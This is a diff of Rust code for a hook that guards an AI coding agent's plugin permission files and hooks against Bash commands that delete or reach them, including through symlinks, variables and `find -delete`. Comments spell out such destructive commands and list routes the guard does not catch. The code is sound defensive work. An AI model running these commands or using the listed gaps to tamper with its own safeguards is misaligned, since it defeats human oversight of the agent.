@@ -77,15 +77,19 @@
 //!   tightenings and comment edits stay open, except that with the Solana switch off a write
 //!   adding `solana: on` asks from Medium.
 //!
-//! A checkout named like the plugin (`safe-ai-skill-fork`) is not protected state: a component
-//! of the project root (`$CLAUDE_PROJECT_DIR` or the session's working directory) never counts as
-//! a data dir name. Read-only use of the binary (`status`, `verify check`, `--version`,
-//! `--help`, bare `mode`) is never blocked, even through the plugin's cache path when the binary
-//! is a simple command's program (after assignments and wrappers such as `env`, `sudo`, `exec`);
-//! the same path as another program's argument is the installed plugin. Matching is deliberately
-//! loose (case-insensitive, blind to quotes and escapes, `$IFS` read as a space, `~`/`$HOME`
-//! expanded, globs honoured) so that it errs towards a false deny. The Bash path reads no files;
-//! it resolves the session's working directory only to decide that bare-word exception.
+//! A checkout named like the plugin (`safe-ai-skill-fork`) is not protected state: a component of
+//! the project root (`$CLAUDE_PROJECT_DIR` or the session's working directory) never counts as a
+//! data dir name. Read-only use of the binary (`status`, `verify check`, `--version`, `--help`,
+//! bare `mode`) is never blocked, even through the plugin's cache path when the binary is a simple
+//! command's program (after assignments and wrappers such as `env`, `sudo`, `exec`); the same path
+//! as another program's argument is the installed plugin. Matching is deliberately loose
+//! (case-insensitive, blind to quotes and escapes, `$IFS` read as a space, `~`/`$HOME` expanded,
+//! globs honoured) so that it errs towards a false deny. The Bash path reads no files. It looks
+//! folders up only to tell where a link leads: the session's working directory for that bare-word
+//! exception, a word whose `..` may follow a link, and a word whose last part could name protected
+//! state, that holds a pattern, or that a recursive reader or an archiver takes whole, read with
+//! its folders resolved as far as they are there ([`reached_through_links`]). A line with more such
+//! words than can be looked up asks.
 //!
 //! The Bash scan is linear in the command and spends from a work [`Budget`] shared with the
 //! secrets scan (units plus a 2 s deadline). A command that exhausts it is asked about ("too
@@ -104,16 +108,26 @@
 //!   `Path.home() / '.safe-ai-skill' / 'grants.json'`,
 //!   `os.environ['CLAUDE_PLUGIN_ROOT'] + '/hooks/hooks.json'`;
 //! - a script written with Write and run later;
-//! - relative paths whose directory cannot be followed: a `cd` to a computed path
-//!   (`cd "$(…)"`), `cd -`, `popd`, a subshell's `cd` read as lasting, or a shell an earlier call
-//!   left in a protected dir when the session cwd does not show it; and a custom
-//!   `$CLAUDE_PLUGIN_DATA` reached through a glob of its own name;
+//! - a relative path whose directory cannot be followed by a name that names nothing protected and
+//!   outside the worst folders: after a `cd` the hook cannot place (a substitution, a variable it
+//!   cannot know, a `..` after a part that is not there), a path counts by its name (`tier.json`)
+//!   and as in the home, the config dir, the project and `/`; also `cd -`, `popd`, a subshell's
+//!   `cd` read as lasting, or a shell an earlier call left in a protected dir when the session cwd
+//!   does not show it; and a custom `$CLAUDE_PLUGIN_DATA` reached through a glob of its own name;
 //! - an absolute path to another installed copy's data dir through a link
 //!   (`/tmp/link/safe-ai-skill-safe-ai-skill` when the live one is `safe-ai-skill-stbr`);
-//! - `find <broad root> -delete` or `-exec`;
-//! - symlinks for Bash (the Write path resolves them), and Windows spellings other than `\`
-//!   separators: a relative name with a trailing dot or space (`safe-ai-skill-stbr.`), 8.3 short
-//!   names, `%USERPROFILE%`.
+//! - `find <broad root> -delete` or `-exec rm` with no name or path filter, which deletes all of a
+//!   folder: the delete guard's from Relaxed up. A `find` whose filters could match an own file
+//!   under its start is refused at every tier ([`find_deletes_own`]);
+//! - for Bash, a link in the folders of a word whose last part names nothing protected and that no
+//!   command takes whole (`ls "$TMPDIR"/ddir`, `rm -rf "$TMPDIR"/c/plugins` with `c` a link to
+//!   `~/.claude`), and a link to a protected file under another name; a link the line points
+//!   elsewhere when it is there (`ln -sfn`), and one it makes other than with `ln`, `cp`, `mv`,
+//!   `rsync` or `ditto` (an unpacker, `git clone`, typed code: [`secretpath::Made`]); and at tier
+//!   Off a link the line makes with no `..` after it and a name it cannot know (only the `..`
+//!   reading holds there). The Write path resolves its links;
+//! - Windows spellings other than `\` separators: a relative name with a trailing dot or space
+//!   (`safe-ai-skill-stbr.`), 8.3 short names, `%USERPROFILE%`.
 
 mod codes;
 mod computed;
@@ -124,7 +138,7 @@ pub(in crate::gates) use computed::TEMP_ROOTS;
 
 use std::borrow::Cow;
 use std::cell::{Cell, OnceCell};
-use std::collections::{BTreeMap, BTreeSet, HashMap};
+use std::collections::{BTreeMap, BTreeSet, HashMap, HashSet};
 use std::ffi::OsString;
 use std::path::{Component, Path, PathBuf};
 use std::rc::Rc;
@@ -138,8 +152,10 @@ use crate::firewall::client;
 use crate::firewall::guard::{self, Managed, Session};
 use crate::gate::Verdict;
 use crate::gates::keyfiles::discard::{self, Along, RestoreFrom, Restored, Stashed};
+use crate::gates::linevalues::{self, one_name, put_variable, uses_variable};
 use crate::gates::sshdir;
 use crate::gates::targets;
+use crate::gates::{finddelete, secretpath};
 use crate::io::Decision;
 use crate::localfs::Landing;
 use crate::policy::tier::{is_worktree_of, project_root, session_dir_in, Tier};
@@ -593,7 +609,7 @@ pub fn decide_bash(command: &str, protected: &Protected) -> Decision {
 /// [`decide_bash`] spending from `budget`, which the caller's later checks share.
 pub fn decide_bash_within(command: &str, protected: &Protected, budget: &mut Budget) -> Decision {
     verdict(
-        scan_bash(command, protected, budget).and_then(|found| match found {
+        scan_bash(command, protected, budget, Links::All).and_then(|found| match found {
             Some(reason) => Ok(Some(reason)),
             None => codes::scan(command, protected, budget),
         }),
@@ -601,9 +617,27 @@ pub fn decide_bash_within(command: &str, protected: &Protected, budget: &mut Bud
 }
 
 /// What tier Off keeps of [`decide_bash`]: runs of the binary by its name and protected state,
-/// not a code hook named elsewhere on the line ([`codes`]).
+/// not a code hook named elsewhere on the line ([`codes`]). Through a link that is there a word
+/// gets what its target spelled out gets; one through a link the line makes is not taken at its
+/// worst ([`Links::There`]).
 fn decide_own_bash(command: &str, protected: &Protected) -> Decision {
-    verdict(scan_bash(command, protected, &mut Budget::default()))
+    verdict(scan_bash(
+        command,
+        protected,
+        &mut Budget::default(),
+        Links::There,
+    ))
+}
+
+/// Which links in a word the tripwire follows to protected state ([`reached_through_links`]).
+#[derive(Debug, Clone, Copy, PartialEq, Eq)]
+enum Links {
+    /// The links that are there: a `..` after one, and one in the folders of a word whose last part
+    /// could name protected state, that holds a pattern, or that a recursive reader or an archiver
+    /// takes whole. What tier Off keeps ([`decide_own_bash`]).
+    There,
+    /// Also a part the line makes or points elsewhere, taken at its worst.
+    All,
 }
 
 fn verdict(found: Result<Option<String>, TooComplex>) -> Decision {
@@ -618,6 +652,7 @@ fn scan_bash(
     command: &str,
     protected: &Protected,
     budget: &mut Budget,
+    links: Links,
 ) -> Result<Option<String>, TooComplex> {
     let mut lower = match may_matter(&command.to_lowercase(), protected) {
         true => mentions::without_patterns(command).to_lowercase(),
@@ -638,17 +673,44 @@ fn scan_bash(
         .then(|| lower.replace(['\'', '"'], "").replace('\\', "/"));
     let mut runs = BinaryRuns::new(command);
     let mut plain_cwd = None;
-    if let Some(reason) = check_text(&posix, protected, &mut runs, &mut plain_cwd, budget)? {
+    let written = Reading::Written;
+    if let Some(reason) = check_text(
+        &posix,
+        protected,
+        &mut runs,
+        &mut plain_cwd,
+        budget,
+        written,
+    )? {
         return Ok(Some(reason));
     }
     if let Some(w) = windows {
-        if let Some(reason) = check_text(&w, protected, &mut runs, &mut plain_cwd, budget)? {
+        if let Some(reason) = check_text(&w, protected, &mut runs, &mut plain_cwd, budget, written)?
+        {
             return Ok(Some(reason));
         }
     }
-    if let Some(reason) = reached_through_links(command, protected) {
+    // The line's own variables as it gives them: `D=$HOME/.claude/plugins/data; rm -rf "$D"/*`
+    // is the same wipe spelled out.
+    let line_values = with_line_values(command, &posix, budget, |text, budget| {
+        let reading = Reading::LineValues;
+        check_text(text, protected, &mut runs, &mut plain_cwd, budget, reading)
+    })?;
+    if let Some(reason) = line_values {
         return Ok(Some(reason));
     }
+    if let Some(reason) = find_deletes_own(command, protected) {
+        return Ok(Some(reason));
+    }
+    let lookups = secretpath::Lookups::enter();
+    if let Some(reason) = reached_through_links(command, protected, links) {
+        return Ok(Some(reason));
+    }
+    // A line with more words to read through their links than the lookups allow is too complex.
+    if secretpath::lookups_spent() {
+        return Err(TooComplex);
+    }
+    drop(lookups);
     // A run whose arguments the text does not show after the binary, which the parser reads:
     // `echo confirm 1 | xargs safe-ai-skill`.
     if posix.contains(BINARY) {
@@ -659,59 +721,1293 @@ fn scan_bash(
     Ok(None)
 }
 
-/// The reason for a word of `command` whose `..` follows a link into protected state: in
-/// `$TMPDIR/l/../grants.json` with `l` a link into the data dir the text spells another place, so
-/// only a lookup of the folders tells ([`targets::Scope::landings`]). A `..` after a part that is
-/// not there may lead wherever a link the line makes there points: the rest after it counts in
-/// each protected place and the folder that holds it (`o/../s*/key` beside the data dir). A
-/// line with no `..` is not looked up.
-fn reached_through_links(command: &str, protected: &Protected) -> Option<String> {
-    if !command.contains("..") {
+/// The reason for a word of `command` that reaches protected state through a link its text does
+/// not show, which only a lookup of its folders tells:
+/// - a `..` after a link: in `$TMPDIR/l/../grants.json`, with `l` a link into the data dir, the
+///   text spells another place ([`targets::Scope::landings`]). A `..` after a part that is not
+///   there may lead wherever a link the line makes there points: the rest after it counts in each
+///   protected place and the folder that holds it (`o/../s*/key` beside the data dir);
+/// - a word whose last part could name protected state, that holds a pattern or ends in `/`, and a
+///   folder a command reads or writes whole ([`folder_operands`]): its folders resolved where their
+///   links lead (`$TMPDIR/p/s*/key`, with `p` a link to the plugins' data folder, is the data dir's
+///   key), as far as they are there ([`secretpath::resolved_prefix`]). So is the value of a
+///   `name=value` word (`dd if=…`) and a path typed code quotes. Other words are not looked up.
+///
+/// A line with neither is not parsed. `links` says whether a part the line makes counts.
+fn reached_through_links(command: &str, protected: &Protected, links: Links) -> Option<String> {
+    let dotdot = command.contains("..");
+    let named = may_name_state_on(command, protected);
+    if !dotdot && !named {
         return None;
     }
     let cwd = protected.session_cwd.as_deref()?;
     let env = |name: &str| std::env::var(name).ok();
     let start = targets::Scope::new(&env, protected.home.as_deref(), None, cwd, false);
+    // At tier Off what could make a link or a folder counts from where it runs on.
+    let start = match links {
+        Links::There => start.in_order(),
+        Links::All => start,
+    };
+    let parsed = shell::parse(command);
+    // What the line makes, whose rest is taken at its worst; not at tier Off.
+    let line = LinkedLine {
+        protected,
+        resolved: OnceCell::new(),
+        made: match links {
+            Links::All => secretpath::Made::of(&parsed, cwd),
+            Links::There => secretpath::Made::default(),
+        },
+        parsed: &parsed,
+        lists: OnceCell::new(),
+        any_names: links == Links::All,
+        wild: Cell::new(true),
+        deletes: Cell::new(false),
+        names_only: Cell::new(false),
+        assigned: line_assignments(&parsed),
+    };
     // The locations with their resolved spellings: a landing is resolved.
-    let resolved = OnceCell::new();
+    let resolved = || line.resolved.get_or_init(|| protected.resolved());
     let mut found = None;
-    targets::walk(&shell::parse(command), start, &mut |cmd, streams, scope| {
+    // After a `cd` the hook cannot place, where the line runs is not known; `through` when that is
+    // through a `..` after a part that is not there, with `beyond` the rest after that `..`, and
+    // `left` that rest for the folder the last `cd` left.
+    let (mut lost, mut through) = (false, false);
+    let mut beyond = PathBuf::new();
+    let mut left: Option<PathBuf> = None;
+    // At tier Off, what the line makes or points elsewhere, for a `..` after it.
+    let made_here: OnceCell<secretpath::Made> = OnceCell::new();
+    let end = targets::walk(&parsed, start, &mut |cmd, streams, scope| {
         if found.is_some() {
             return;
         }
-        let redirected = streams.into_iter().flat_map(|s| &s.redirections);
-        let written = redirected.filter_map(|r| r.target.as_ref());
-        for word in cmd.words.iter().chain(written) {
-            for landing in scope.landings(word) {
-                let resolved = resolved.get_or_init(|| protected.resolved());
-                let places = match landing {
-                    Landing::Moved(path) => vec![normalize_path(&path.to_string_lossy())],
-                    Landing::Unknown { tail } => unplaced(&tail, resolved),
-                    Landing::Plain => Vec::new(),
-                };
-                let kind = places
-                    .iter()
-                    .find_map(|place| protected_kind(place, resolved, Names::Live));
-                if let Some(kind) = kind {
-                    found = Some(path_reason(&word.text, kind));
-                    return;
+        let placed = scope;
+        let cd_unplaced = scope.unplaced_dir();
+        let elsewhere = (lost || cd_unplaced).then(|| secretpath::unplaced_scope(scope));
+        let scope = elsewhere.as_ref().unwrap_or(scope);
+        // At tier Off a pattern after such a `cd` counts only through a `..`.
+        let placed_here = !(lost || cd_unplaced);
+        line.wild.set(links == Links::All || placed_here || through);
+        line.deletes.set(DELETERS.contains(&cmd.program().as_str()));
+        line.names_only
+            .set(NAMES_ONLY.contains(&cmd.program().as_str()));
+        if matches!(cmd.program().as_str(), "cd" | "pushd") {
+            let target = cmd.words.iter().skip(1).find(|w| !w.text.starts_with('-'));
+            let relative = target.is_some_and(|w| !w.text.starts_with(['/', '~', '$']));
+            let dotdot = secretpath::cd_through_unplaced_dotdot(cmd, placed);
+            let was = through.then(|| beyond.clone());
+            lost = secretpath::cd_lost(cmd, placed, lost);
+            through = lost && (dotdot.is_some() || (through && relative));
+            beyond = match (dotdot, target) {
+                (Some(tail), _) => tail,
+                (None, Some(target)) if was.is_some() && through => {
+                    past_start(&beyond.join(&target.text))
                 }
+                _ => PathBuf::new(),
+            };
+            left = was;
+        }
+        let redirected = streams.into_iter().flat_map(|s| &s.redirections);
+        let written: Vec<&Word> = redirected.filter_map(|r| r.target.as_ref()).collect();
+        // Where a copy puts what it takes, with the names it puts there; and the folders the
+        // command reads or fills with all in them, under names the line does not give.
+        let (into, whole) = match dotdot {
+            true => (into_folders(cmd), whole_folders(cmd)),
+            false => (Vec::new(), Vec::new()),
+        };
+        let folder = |text: &str| {
+            whole.iter().any(|w| w == text) || into.iter().any(|(dest, _)| dest == text)
+        };
+        // Beyond such a `..`, a folder named from where the command runs is the rest after it, so
+        // what reads or fills it with all in it is judged as through that `..`
+        // (`cd new/.. && tar -czf x.tgz .`), the folder an unpacker writes in when it names none
+        // among them (`cd new/.. && tar -xf a.tar`), and `"$OLDPWD"` after the next `cd`.
+        let mut unnamed: Vec<Word> = Vec::new();
+        if through {
+            let texts = whole.iter().chain(into.iter().map(|(dest, _)| dest));
+            let texts = texts.filter(|text| !cmd.words.iter().any(|w| w.text == **text));
+            unnamed.extend(texts.map(|text| Word::spelled(text)));
+        }
+        let here = through.then_some(beyond.as_path());
+        let words = cmd.words.iter().chain(written.iter().copied());
+        for word in words.chain(&unnamed) {
+            let mut landings = match dotdot {
+                true => scope.landings(word),
+                false => Vec::new(),
+            };
+            // A link that is there but that the line points elsewhere first
+            // (`ln -sfn ~/sub tl && rm -rf tl/../*`): at Off the `..` after it is taken at its
+            // worst, as above it, once a command before this one or this one could make a link.
+            if dotdot && links == Links::There && scope.links_may() {
+                let made = made_here.get_or_init(|| secretpath::Made::of(&parsed, cwd));
+                landings.extend(made_landings(word, scope, made));
+            }
+            if folder(&word.text) {
+                let tail = beyond_here(word, here, left.as_deref());
+                landings.extend(tail.map(|tail| Landing::Unknown { tail }));
+            }
+            let mut places = Vec::new();
+            for landing in landings {
+                match landing {
+                    Landing::Moved(path) => places.push(normalize_path(&path.to_string_lossy())),
+                    Landing::Unknown { tail } => {
+                        places.extend(unplaced(&tail, resolved()));
+                        // Into a folder that cannot be placed: each name the copy puts there, as
+                        // the rest after it (`cp -r hooks new/..`); any name when it does not say.
+                        let names = into.iter().find(|(dest, _)| *dest == word.text);
+                        match names.map(|(_, names)| names) {
+                            Some(Some(names)) => {
+                                for name in names {
+                                    places.extend(unplaced(&tail.join(name), resolved()));
+                                }
+                            }
+                            Some(None) => places.extend(own_folders(resolved())),
+                            None => {}
+                        }
+                        // A folder read or filled with all in it may be one of ours, or hold one
+                        // (`tar -czf x.tgz new/..`, `tar -xf a.tar -C new/..`).
+                        if whole.contains(&word.text) && holds_own(&tail, resolved()) {
+                            places.extend(own_folders(resolved()));
+                        }
+                    }
+                    Landing::Plain => {}
+                }
+            }
+            let kind = places
+                .iter()
+                .find_map(|place| protected_kind(place, resolved(), Names::Live));
+            if let Some(kind) = kind {
+                found = Some(path_reason(&word.text, kind));
+                return;
+            }
+        }
+        if !named {
+            return;
+        }
+        // The program a command runs is not a file it reads or writes: the binary run by its
+        // cache path is read-only use, and the text scan judges a run of it.
+        let at = parsed.commands.iter().position(|c| std::ptr::eq(c, cmd));
+        let feeds = at.is_some_and(|at| crate::gates::finddelete::feeds_deleter(&parsed, at));
+        let ended = ended_words(cmd, feeds);
+        let removed = removed_words(cmd, feeds);
+        let unentered = unentered_words(cmd);
+        for (word, whole) in opened_words(cmd, &written) {
+            let takes = Takes {
+                whole,
+                ends: ended.contains(&word.text),
+                removes: removed.contains(&word.text),
+                enters: !unentered.contains(&word.text),
+            };
+            if let Some((kind, holds)) = line.kind(&word, takes, scope) {
+                found = Some(match holds {
+                    true => holds_reason(&word.text, kind),
+                    false => path_reason(&word.text, kind),
+                });
+                return;
             }
         }
     });
-    found
+    if found.is_some() || !named {
+        return found;
+    }
+    // What a loop or a group reads or writes, and a redirect with no command (`> f`).
+    let end = match lost || end.unplaced_dir() {
+        true => secretpath::unplaced_scope(&end),
+        false => end,
+    };
+    let files = parsed.input_files.iter().chain(&parsed.output_files);
+    let mut files = files.filter(|file| !parsed.is_claimed(file));
+    files.find_map(|file| {
+        let (kind, _) = line.kind(&Word::spelled(file), Takes::default(), &end)?;
+        Some(path_reason(file, kind))
+    })
 }
 
+/// How a command takes one of its words ([`LinkedLine::kind`]).
+#[derive(Debug, Clone, Copy)]
+struct Takes {
+    /// It reads or writes the folder with all in it ([`folder_operands`]).
+    whole: bool,
+    /// It removes, moves away or locks it ([`ended_words`]).
+    ends: bool,
+    /// It removes or moves it away with all below it ([`removed_words`]).
+    removes: bool,
+    /// It goes where a link at its end leads; a delete or a finder that does not enter one takes
+    /// the link itself ([`unentered_words`]).
+    enters: bool,
+}
+
+impl Default for Takes {
+    fn default() -> Takes {
+        Takes {
+            whole: false,
+            ends: false,
+            removes: false,
+            enters: true,
+        }
+    }
+}
+
+/// What the words of one line are read through their links with ([`LinkedLine::kind`]).
+struct LinkedLine<'a> {
+    protected: &'a Protected,
+    /// The locations with their resolved spellings, made on first use.
+    resolved: OnceCell<Protected>,
+    /// What the line makes ([`secretpath::Made`]).
+    made: secretpath::Made,
+    parsed: &'a shell::Parsed,
+    /// Whether the line only lists names and sizes, read on first use.
+    lists: OnceCell<bool>,
+    /// A part the hook cannot know stands for any name; not at tier Off.
+    any_names: bool,
+    /// After a `cd` the hook cannot place, a relative pattern may name what we protect: at tier Off
+    /// only through a `..` after a part that is not there.
+    wild: Cell<bool>,
+    /// The command deletes what it names, and takes a link at the end as itself (`rm`).
+    deletes: Cell<bool>,
+    /// The command shows names and sizes at most (`ls`, `stat`): at tier Off it says nothing of
+    /// what a part the hook cannot know may be.
+    names_only: Cell<bool>,
+    /// The line's own assignments as written (`D=$HOME/.claude/plugins/$(cat n.txt)`): a word
+    /// that holds one of them is read with its value in place too ([`own_readings`]).
+    assigned: Vec<(String, String)>,
+}
+
+/// The assignments of the line `parsed` as written, a prefix's too: each name with its value.
+fn line_assignments(parsed: &shell::Parsed) -> Vec<(String, String)> {
+    let words = parsed.steps.iter().flat_map(|step| match step {
+        shell::Step::Assign(word) => std::slice::from_ref(word),
+        shell::Step::Prefix(words) => words.as_slice(),
+        _ => &[],
+    });
+    let given = words.filter_map(|word| linevalues::assignment(&word.text));
+    given
+        .map(|(name, value)| (name.to_string(), value.to_string()))
+        .collect()
+}
+
+/// Programs that show names, sizes and counts at most.
+const NAMES_ONLY: [&str; 9] = [
+    "ls", "gls", "dir", "stat", "gstat", "du", "gdu", "tree", "file",
+];
+
+impl LinkedLine<'_> {
+    /// The protected state `word`, for a command that sees `scope`, reaches through its links
+    /// ([`linked_places`], taken as `takes` says), and whether it reaches it as a folder that holds
+    /// it. A resolved place is judged by where it is, not by a name in it: `echo <data dir name>`
+    /// in a project reached through a link names no data dir. Through a part the line makes, the
+    /// rest may be anywhere ([`unplaced`]). As for the text scan, a wide glob in a home on a line
+    /// that only lists names no data dir ([`spells_no_name`]). What removes or moves away a folder
+    /// from the config folder down to our own takes them with it ([`own_below`], finding A).
+    fn kind(&self, word: &Word, takes: Takes, scope: &targets::Scope) -> Option<(Kind, bool)> {
+        let any_names = self.any_names;
+        let (wild, deletes) = (self.wild.get(), self.deletes.get());
+        let (linked, rests, removed) = linked_places(
+            word,
+            scope,
+            self.protected,
+            takes,
+            (&self.made, &self.assigned),
+            any_names,
+            wild,
+            deletes,
+        );
+        if linked.is_empty() && rests.is_empty() && removed.is_empty() {
+            return None;
+        }
+        let resolved = self.resolved.get_or_init(|| self.protected.resolved());
+        let below = removed.iter().flat_map(|place| own_below(place, resolved));
+        let held = below.map(|path| protected_kind(&path, resolved, Names::Live));
+        if let Some(kind) = held.flatten().next() {
+            return Some((kind, true));
+        }
+        let rests = rests.iter().flat_map(|rest| unplaced(rest, resolved));
+        let rests = rests.map(|path| Place {
+            path,
+            names: Names::Live,
+            guess: false,
+        });
+        let mut places = rests.chain(linked);
+        let lists = || {
+            *self
+                .lists
+                .get_or_init(|| super::creddump::only_lists(self.parsed))
+        };
+        // Any name in a home may be the legacy data dir: a state file in it counts, not every
+        // file of any folder there (`~/$p/README.md`).
+        let state = |place: &str| {
+            let last = place.trim_end_matches('/').rsplit('/').next();
+            last.is_some_and(|last| !last.contains(GLOB) && is_state_component(last))
+        };
+        places.find_map(
+            |place| match protected_kind(&place.path, resolved, place.names)? {
+                Kind::HomeDataDir if spells_no_name(&place.path) && lists() => None,
+                Kind::HomeDataDir if place.guess && !state(&place.path) => None,
+                // Names the hook cannot know (`repos/$OWNER/$REPO/releases/latest`) lead to a
+                // project's state only through a part of it spelled out.
+                Kind::ProjectState if place.guess && !spells_project_state(&place.path) => None,
+                // At tier Off a listing says nothing of what an unknown part may be.
+                _ if place.guess && !any_names && self.names_only.get() => None,
+                kind => Some((kind, false)),
+            },
+        )
+    }
+}
+
+/// The own folders (a data dir, the plugin's hooks) that removing the folder `place` takes with it,
+/// where `place` is Claude Code's config folder or a folder between it and them: as
+/// `rm -rf ~/.claude/plugins/data` does (finding A). The home and up are the delete guard's, and
+/// not at tier Off.
+fn own_below(place: &str, protected: &Protected) -> Vec<String> {
+    let place = place.trim_end_matches('/');
+    let within = |root: &str| place == root || place.starts_with(&format!("{root}/"));
+    if place.is_empty() || !protected.config_roots.iter().any(|root| within(root)) {
+        return Vec::new();
+    }
+    let below = format!("{place}/");
+    let own = own_folders(protected).into_iter();
+    own.filter(|path| path.starts_with(&below)).collect()
+}
+
+/// `path` with its folders resolved where their links lead and its last part as itself, as a
+/// delete, a move or a finder that does not enter it takes a link there. `None` when that reads the
+/// same as `path`.
+fn link_as_itself(path: &Path) -> Option<PathBuf> {
+    let name = path.file_name()?;
+    let parent = secretpath::resolved_prefix(path.parent()?)?;
+    Some(parent.join(name))
+}
+
+/// Programs that delete what they name, a link at the end as itself.
+const DELETERS: [&str; 7] = ["rm", "grm", "unlink", "rmdir", "shred", "srm", "trash"];
+
+/// The words `cmd` removes, moves away or locks, as spelled: what a deleter names, what `mv`
+/// moves, what a mode, owner or flag change names after its mode, owner or flags, and where a
+/// finder starts when it deletes all it finds there, with no name or path test, or hands it to an
+/// `xargs` deleter (`feeds`).
+fn ended_words(cmd: &SimpleCommand, feeds: bool) -> Vec<String> {
+    if let Some(finder) = crate::gates::finddelete::Finder::read(cmd) {
+        return match (finder.deletes() || feeds) && !finder.named() {
+            true => finder.start_words().into_iter().map(|w| w.text).collect(),
+            false => Vec::new(),
+        };
+    }
+    let program = cmd.program();
+    let args = cmd.words.get(1..).unwrap_or_default();
+    let operands = args.iter().filter(|w| !w.text.starts_with('-'));
+    let operands = operands.map(|w| w.text.clone());
+    match program.as_str() {
+        p if DELETERS.contains(&p) => operands.collect(),
+        "mv" | "gmv" => crate::gates::copyargs::copy_args(cmd)
+            .map(|copy| copy.sources.into_iter().map(|w| w.text).collect())
+            .unwrap_or_default(),
+        "chmod" | "chown" | "chgrp" | "chflags" | "chattr" => operands.skip(1).collect(),
+        _ => Vec::new(),
+    }
+}
+
+/// The words `cmd` removes or moves away with all below them (finding A): a recursive deleter's
+/// operands (`rm -rf`, `trash`), what `mv` moves, and where a finder starts when it deletes all it
+/// finds there, with no name or path test, or hands it to an `xargs` deleter (`feeds`).
+fn removed_words(cmd: &SimpleCommand, feeds: bool) -> Vec<String> {
+    if crate::gates::finddelete::Finder::read(cmd).is_some() {
+        return ended_words(cmd, feeds);
+    }
+    let args = cmd.words.get(1..).unwrap_or_default();
+    match cmd.program().as_str() {
+        "rm" | "grm" | "srm" => match deleter_operands(args) {
+            (operands, true) => operands,
+            (_, false) => Vec::new(),
+        },
+        "trash" => deleter_operands(args).0,
+        "mv" | "gmv" => ended_words(cmd, feeds),
+        _ => Vec::new(),
+    }
+}
+
+/// A deleter's operands as written, past its options (`--` ends them), and whether an option of its
+/// removes folders with all below them (`-r`, `-R`, `-rf`, `--recursive`).
+fn deleter_operands(args: &[Word]) -> (Vec<String>, bool) {
+    let (mut operands, mut recursive, mut options) = (Vec::new(), false, true);
+    for word in args {
+        let text = word.text.as_str();
+        match options {
+            true if text == "--" => options = false,
+            true if text.starts_with("--") => recursive |= text == "--recursive",
+            true if text.len() > 1 && text.starts_with('-') => {
+                recursive |= text.contains(['r', 'R']);
+            }
+            _ => operands.push(word.text.clone()),
+        }
+    }
+    (operands, recursive)
+}
+
+/// The words of `cmd` that take a link at their end as itself: a deleter's or `mv`'s operands with
+/// no slash after them, and a finder's starts it does not enter. Where such a word leads is not
+/// what the command reaches (`find "$TMPDIR"/ddir -name key -delete`).
+fn unentered_words(cmd: &SimpleCommand) -> Vec<String> {
+    if let Some(finder) = crate::gates::finddelete::Finder::read(cmd) {
+        let starts = finder.start_words().into_iter();
+        return starts
+            .map(|w| w.text)
+            .filter(|t| !finder.enters(t))
+            .collect();
+    }
+    let args = cmd.words.get(1..).unwrap_or_default();
+    let words = match cmd.program().as_str() {
+        p if DELETERS.contains(&p) => deleter_operands(args).0,
+        "mv" | "gmv" => ended_words(cmd, false),
+        _ => Vec::new(),
+    };
+    words
+        .into_iter()
+        .filter(|text| !enters_link(text))
+        .collect()
+}
+
+/// Whether a path spelled `text` enters a link at its end: a slash or `/.` after it.
+fn enters_link(text: &str) -> bool {
+    text.ends_with('/') || text.ends_with("/.") || matches!(text, "." | "..")
+}
+
+/// The words `cmd` may open a file or a folder by, each with whether it takes it whole: a folder it
+/// reads or writes with all in it ([`folder_operands`]), and any place it writes, whatever its name
+/// ([`written_words`]). Its arguments and the `written` targets of its redirects, the value of a
+/// `name=value` argument that holds a `/` (`dd if=…`), and for typed code the paths it quotes
+/// ([`quoted_paths`]).
+fn opened_words(cmd: &SimpleCommand, written: &[&Word]) -> Vec<(Word, bool)> {
+    let mut folders = folder_operands(cmd);
+    folders.extend(written_words(cmd, written));
+    let whole = |word: &Word| folders.iter().any(|folder| folder.text == word.text);
+    let args = cmd.words.get(1..).unwrap_or_default();
+    let code = shell::interpreter_at(&cmd.words).is_some();
+    let mut out: Vec<(Word, bool)> = Vec::new();
+    for word in args.iter().chain(written.iter().copied()) {
+        out.push((word.clone(), whole(word)));
+        if let Some((_, value)) = word.text.split_once('=').filter(|(_, v)| v.contains('/')) {
+            let value = value.to_string();
+            out.push((
+                Word {
+                    text: value,
+                    ..word.clone()
+                },
+                false,
+            ));
+        }
+        for path in quoted_paths(&word.text).into_iter().filter(|_| code) {
+            let dynamic = path.contains('$');
+            let text = path.to_string();
+            out.push((
+                Word {
+                    text,
+                    dynamic,
+                    ..Word::default()
+                },
+                false,
+            ));
+        }
+    }
+    let attached = folders
+        .iter()
+        .filter(|f| !args.iter().any(|w| w.text == f.text));
+    out.extend(attached.map(|folder| (folder.clone(), true)));
+    out
+}
+
+/// The folders `cmd` reads or writes with everything below them: the roots of a recursive reader or
+/// an archiver ([`crate::gates::history::tree_roots`]) and every place `find` starts from; where a
+/// copy, a move or a link goes (`cp`, `mv`, `rsync`, `ditto`, `scp`, `install`, `ln`, `rclone`:
+/// `-t`, or the last operand); where an unpacker writes (`tar -C`, `unzip -d`, `7z -o`); and where
+/// `git clone` checks out.
+fn folder_operands(cmd: &SimpleCommand) -> Vec<Word> {
+    let program = cmd.program();
+    let args = cmd.words.get(1..).unwrap_or_default();
+    let roots = crate::gates::history::tree_roots(&program, args);
+    let mut out: Vec<Word> = roots.into_iter().flatten().cloned().collect();
+    let operands: Vec<&Word> = args.iter().filter(|w| !w.text.starts_with('-')).collect();
+    // The value of each of `flags`: the next word, or what follows `=`.
+    let values = |flags: &[&str]| -> Vec<Word> {
+        let mut found = Vec::new();
+        for (i, word) in args.iter().enumerate() {
+            for flag in flags {
+                if word.text == *flag {
+                    found.extend(args.get(i + 1).cloned());
+                } else if let Some(value) = word.text.strip_prefix(&format!("{flag}=")) {
+                    let text = value.to_string();
+                    found.push(Word {
+                        text,
+                        ..word.clone()
+                    });
+                }
+            }
+        }
+        found
+    };
+    // Where a finder starts (`find`, `gfind`, `bfs`, `busybox find`, `fd`), by its one reader.
+    if let Some(finder) = crate::gates::finddelete::Finder::read(cmd) {
+        out.extend(finder.start_words());
+        return out;
+    }
+    match program.as_str() {
+        // Where a copy, move, install or link goes, however it is spelled.
+        "cp" | "gcp" | "mv" | "gmv" | "install" | "ginstall" | "ln" | "gln" => {
+            out.extend(copy_destination(cmd));
+        }
+        "rsync" | "ditto" | "scp" | "rclone" => {
+            match values(&["-t", "--target-directory"]).as_slice() {
+                [] => out.extend(operands.last().map(|w| (*w).clone())),
+                targets => out.extend(targets.iter().cloned()),
+            }
+        }
+        "tar" | "gtar" | "bsdtar" => out.extend(values(&["-C", "--directory", "--cd"])),
+        "unzip" => out.extend(values(&["-d"])),
